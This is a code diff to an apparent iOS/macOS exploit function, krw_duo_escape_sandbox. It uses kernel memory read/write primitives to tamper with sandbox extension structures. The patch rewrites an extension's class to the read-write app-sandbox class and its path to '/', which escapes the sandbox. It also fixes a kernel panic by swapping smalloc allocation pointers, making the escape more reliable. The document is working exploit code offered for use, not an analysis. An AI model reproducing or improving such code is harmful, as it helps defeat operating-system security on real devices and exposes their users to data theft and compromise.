@@ -10382,16 +10382,40 @@ BOOL krw_duo_escape_sandbox(krw_log_block_t logger, NSError **error) {
             @"sandbox escape found no suitable read-class extension");
         goto done;
     }
-    uint64_t classPtr = data + 0x20;
-    if ((classPtr & 7) != 0) {
-        operationError = RCError(251,
-            @"sandbox escape class buffer was not qword aligned");
-        goto done;
-    }
-    (void)dataLength;
     uint64_t oldClassPtr = 0;
     if (!RCDuoSbxReadPointer(hdr + 0x10, &oldClassPtr, &operationError,
                              @"sbx old class ptr")) {
+        goto done;
+    }
+    /* Both class_name and extension path are smalloc-tracked allocations.
+     * The previous code pointed class_name at data+0x20 (an interior pointer
+     * with no allocation header). When SMR later reclaimed the class node,
+     * sandbox called sfree(data+0x20) and panicked in smalloc.c:192.  Swap
+     * ownership of the two real allocations instead: the extension path
+     * buffer is large enough for the 33-byte read-write class name and the
+     * old class-name buffer is large enough for "/".  Both pointers then stay
+     * at valid allocation starts and can be freed safely. */
+    if (dataLength < 0x41 || (data & 7) != 0 || (oldClassPtr & 7) != 0) {
+        operationError = RCError(251,
+            @"sandbox escape buffers were not safely aligned/sized");
+        goto done;
+    }
+    uint64_t dataHeader = 0, classHeader = 0;
+    if (!RCRead64(data - 0x10, &dataHeader, &operationError,
+                  @"sbx data alloc header") ||
+        !RCRead64(oldClassPtr - 0x10, &classHeader, &operationError,
+                  @"sbx class alloc header")) {
+        goto done;
+    }
+    const uint64_t smallocMagic = UINT64_C(0x73626f78);
+    if ((dataHeader & UINT64_C(0x7fffffff)) != smallocMagic ||
+        (dataHeader & UINT64_C(0x80000000)) == 0 ||
+        (classHeader & UINT64_C(0x7fffffff)) != smallocMagic ||
+        (classHeader & UINT64_C(0x80000000)) == 0) {
+        operationError = RCError(251, [NSString stringWithFormat:
+            @"sandbox escape allocations were not tracked smalloc objects data=0x%016llx class=0x%016llx",
+            (unsigned long long)dataHeader,
+            (unsigned long long)classHeader]);
         goto done;
     }
     uint64_t next = 0, newHead = 0;
@@ -10402,64 +10426,75 @@ BOOL krw_duo_escape_sandbox(krw_log_block_t logger, NSError **error) {
         goto done;
     }
     RCLog(logger,
-          @"RC DUO SBX chosen hdr=0x%016llx ext=0x%016llx data=0x%016llx len=0x%llx class=0x%016llx next=0x%016llx newhead=0x%016llx oldclass=0x%016llx",
+          @"RC DUO SBX chosen hdr=0x%016llx ext=0x%016llx data=0x%016llx len=0x%llx class=0x%016llx next=0x%016llx newhead=0x%016llx oldclass=0x%016llx datahdr=0x%016llx classhdr=0x%016llx",
           (unsigned long long)hdr, (unsigned long long)ext,
           (unsigned long long)data, (unsigned long long)dataLength,
-          (unsigned long long)classPtr, (unsigned long long)next,
-          (unsigned long long)newHead, (unsigned long long)oldClassPtr);
+          (unsigned long long)data, (unsigned long long)next,
+          (unsigned long long)newHead, (unsigned long long)oldClassPtr,
+          (unsigned long long)dataHeader,
+          (unsigned long long)classHeader);
     /* 1. Unlink the node from bucket 4 first.  A transient NULL bucket head
      * or truncated chain simply makes sandbox extension lookup return NULL;
      * it can no longer observe this node's class pointer becoming NULL. */
     uint64_t unlinkAddress = prev ? prev : (extSet + 4 * 8);
     if (!RCWrite64(unlinkAddress, next, &operationError,
                    @"sbx unlink node")) goto done;
-    /* 2. Rewrite the class string in the extension data buffer while the
-     * node is unreachable. */
+    /* 2. Rewrite the class string at the data allocation start (data), and
+     * the extension path "/" at the old class allocation start. */
     const char *rwClass = "com.apple.app-sandbox.read-write";
     uint8_t classBytes[32] = {0};
     memcpy(classBytes, rwClass, strlen(rwClass));
     for (unsigned q = 0; q < 4; ++q) {
         uint64_t word = 0;
         memcpy(&word, classBytes + q * 8, 8);
-        if (!RCWrite64(classPtr + q * 8, word, &operationError,
+        if (!RCWrite64(data + q * 8, word, &operationError,
                        @"sbx class string")) goto done;
     }
     uint64_t classTail = 0;
-    if (!RCRead64(classPtr + 32, &classTail, &operationError,
+    if (!RCRead64(data + 32, &classTail, &operationError,
                   @"sbx class tail read") ||
-        !RCWrite64(classPtr + 32, classTail & ~UINT64_C(0xff),
+        !RCWrite64(data + 32, classTail & ~UINT64_C(0xff),
                    &operationError, @"sbx class tail write")) goto done;
     for (unsigned q = 0; q < 4; ++q) {
         uint64_t want = 0, got = 0;
         memcpy(&want, classBytes + q * 8, 8);
-        if (!RCRead64(classPtr + q * 8, &got, &operationError,
+        if (!RCRead64(data + q * 8, &got, &operationError,
                       @"sbx class verify") || got != want) {
             operationError = RCError(252,
                 @"sandbox escape class string did not verify");
             goto done;
         }
     }
-    /* 3. Repoint the node class and next pointer while it is unlinked. */
-    if (!RCWrite64(hdr + 0x10, classPtr, &operationError,
+    if (!RCWrite64(oldClassPtr, UINT64_C(0x2f), &operationError,
+                   @"sbx ext path")) goto done;
+    /* 3. Swap the two pointers while the node is unlinked. */
+    if (!RCWrite64(hdr + 0x10, data, &operationError,
                    @"sbx hdr class ptr")) goto done;
     uint64_t classPtrReadback = 0;
     if (!RCRead64(hdr + 0x10, &classPtrReadback, &operationError,
                   @"sbx hdr class ptr verify") ||
-        classPtrReadback != classPtr) {
+        classPtrReadback != data) {
         operationError = RCError(252,
             @"sandbox escape hdr class pointer did not verify");
         goto done;
     }
-    if (!RCWrite64(hdr, newHead, &operationError,
-                   @"sbx node next")) goto done;
-    /* 4. Patch the extension path and length while the node is unlinked. */
-    if (!RCWrite64(data, UINT64_C(0x2f), &operationError,
-                   @"sbx ext path") ||
-        !RCWrite64(ext + 0x48, UINT64_C(1), &operationError,
-                   @"sbx ext path length")) {
+    if (!RCWrite64(ext + 0x40, oldClassPtr, &operationError,
+                   @"sbx ext path ptr")) goto done;
+    uint64_t pathPtrReadback = 0;
+    if (!RCRead64(ext + 0x40, &pathPtrReadback, &operationError,
+                  @"sbx ext path ptr verify") ||
+        pathPtrReadback != oldClassPtr) {
+        operationError = RCError(252,
+            @"sandbox escape extension path pointer did not verify");
         goto done;
     }
-    /* 5. Publish the node into bucket 0 only after it is fully valid. */
+    if (!RCWrite64(ext + 0x48, UINT64_C(1), &operationError,
+                   @"sbx ext path length") ||
+        !RCWrite64(hdr, newHead, &operationError,
+                   @"sbx node next")) {
+        goto done;
+    }
+    /* 4. Publish the node into bucket 0 only after it is fully valid. */
     if (!RCWrite64(extSet, hdr, &operationError,
                    @"sbx insert node")) goto done;
     if (!RCReadSessionEnd(&endError, @"sbx escape")) {
